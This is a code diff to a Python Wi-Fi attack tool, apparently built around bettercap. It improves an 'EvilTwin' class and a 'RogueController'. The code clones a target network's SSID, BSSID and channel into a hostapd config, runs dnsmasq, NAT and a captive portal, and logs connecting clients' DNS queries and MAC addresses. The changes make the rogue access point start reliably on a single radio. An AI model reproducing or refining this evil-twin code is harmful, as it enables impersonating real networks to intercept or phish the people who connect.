@@ -1006,14 +1006,16 @@ class EvilTwin:
     QUERY = re.compile(r"query\[[^\]]+\] (\S+) from ")
     STATION = re.compile(r"Station ([0-9a-fA-F]{2}(?::[0-9a-fA-F]{2}){5})")
 
-    def __init__(self, monif, system=None, iface=TWIN_IFACE, portal=None, twin_dir=TWIN_DIR):
+    def __init__(self, monif, system=None, iface=TWIN_IFACE, portal=None, twin_dir=TWIN_DIR, settle=1.5):
         self.monif = monif
         self.system = system or System()
         self.iface = iface
         self.portal = portal if portal is not None else Portal()
+        self.settle = settle
         self.dir = twin_dir
         self.LEASES = os.path.join(twin_dir, "leases")
         self.DNS_LOG = os.path.join(twin_dir, "dns.log")
+        self.HOSTAPD_LOG = os.path.join(twin_dir, "hostapd.log")
         self.HOSTAPD_CONF = os.path.join(twin_dir, "hostapd.conf")
         self.DNSMASQ_CONF = os.path.join(twin_dir, "dnsmasq.conf")
         self.hostapd = self.dnsmasq = None
@@ -1030,7 +1032,7 @@ class EvilTwin:
         lines = ["interface=%s" % self.iface, "driver=nl80211",
                  "ssid2=%s" % ssid_bytes.hex(), "utf8_ssid=1", "bssid=%s" % bssid,
                  "hw_mode=%s" % ("a" if channel >= 36 else "g"), "channel=%d" % channel,
-                 "ignore_broadcast_ssid=0"]
+                 "auth_algs=1", "wmm_enabled=1", "ieee80211n=1", "ignore_broadcast_ssid=0"]
         return "\n".join(lines) + "\n"
 
     def _dnsmasq_conf(self):
@@ -1057,7 +1059,7 @@ class EvilTwin:
             raise RogueError("no_ap")
         try:
             os.makedirs(self.dir, mode=0o755, exist_ok=True)
-            for path in (self.LEASES, self.DNS_LOG):
+            for path in (self.LEASES, self.DNS_LOG, self.HOSTAPD_LOG):
                 open(path, "w").close()
             self._write(self.HOSTAPD_CONF, self._hostapd_conf(ssid_bytes, bssid, channel))
             self._write(self.DNSMASQ_CONF, self._dnsmasq_conf())
@@ -1068,12 +1070,21 @@ class EvilTwin:
             s.try_run(["iw", "dev", self.iface, "del"])
             if not s.try_run(["iw", "dev", self.monif, "interface", "add", self.iface, "type", "__ap"]):
                 raise RogueError("failed")
+            # One radio: take the monitor interface off the shared phy so the AP owns
+            # the channel. Without this the card keeps leaving the channel and no client
+            # can associate. It is put back up on stop.
+            s.try_run(["ip", "link", "set", self.monif, "down"])
             s.try_run(["ip", "link", "set", self.iface, "address", bssid])
             if not (s.try_run(["ip", "addr", "flush", "dev", self.iface])
                     and s.try_run(["ip", "addr", "add", TWIN_CIDR, "dev", self.iface])
                     and s.try_run(["ip", "link", "set", self.iface, "up"])):
                 raise RogueError("failed")
-            self.hostapd = s.spawn(["hostapd", self.HOSTAPD_CONF])
+            self.hostapd = s.spawn(["hostapd", "-f", self.HOSTAPD_LOG, self.HOSTAPD_CONF])
+            if self.settle:
+                time.sleep(self.settle)
+            if self.hostapd.poll() is not None:
+                # hostapd gave up at once; its log says why (busy channel, bad param…).
+                raise RogueError("failed")
             self.dnsmasq = s.spawn(["dnsmasq", "--keep-in-foreground", "--conf-file=" + self.DNSMASQ_CONF])
             self._nat_up()
             self.portal.start()
@@ -1120,6 +1131,8 @@ class EvilTwin:
         self.system.try_run(["ip", "addr", "flush", "dev", self.iface])
         self.system.try_run(["ip", "link", "set", self.iface, "down"])
         self.system.try_run(["iw", "dev", self.iface, "del"])
+        # Give the radio back to the monitor interface for bettercap.
+        self.system.try_run(["ip", "link", "set", self.monif, "up"])
         self.up = False
 
     def _clients(self):
@@ -1524,28 +1537,32 @@ class RogueController:
                 raise RogueError("no_ap")
             channels = list(wifi["channels"])
             started_wifi = not wifi["running"]
-            # The real evil twin: hostapd serves the AP, so bettercap only keeps recon
-            # on the twin's channel; there is no cloned beacon and no encryption flag.
+            # The real evil twin: hostapd serves the AP on the one radio, so bettercap
+            # recon is stopped to free the card; the twin takes the monitor interface
+            # off the phy itself. No cloned beacon, no encryption flag.
             if portal and self.twin is not None:
                 try:
-                    if started_wifi:
-                        self._run_locked("wifi.recon on")
-                    self._run_locked("wifi.recon.channel %d" % info["channel"])
+                    if wifi["running"]:
+                        self._run_locked("wifi.recon off", timeout=self.STOP_TIMEOUT)
                 except BettercapError:
-                    self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
                     self._clear_locked()
                     self.status_cache = None
                     raise RogueError("failed")
                 try:
                     self.twin.start(info["ssid"].encode("utf-8", "replace"), info["bssid"], info["channel"])
                 except RogueError:
-                    self._restore_locked(started_wifi, channels, self.STOP_TIMEOUT)
+                    if wifi["running"]:
+                        try:
+                            self._run_locked("wifi.recon on")
+                        except BettercapError:
+                            pass
                     self._clear_locked()
                     self.status_cache = None
                     raise
                 self.active, self.item, self.encrypted = True, item, False
                 self.portal, self.twin_on = True, True
-                self.started_wifi, self.original_channels = started_wifi, channels
+                # If recon was running, it must be turned back on at stop.
+                self.started_wifi, self.original_channels = not wifi["running"], channels
                 self.status_cache = None
                 log.info("[gotchidock] evil twin started")
                 return self._status_locked(force=True, item=item)
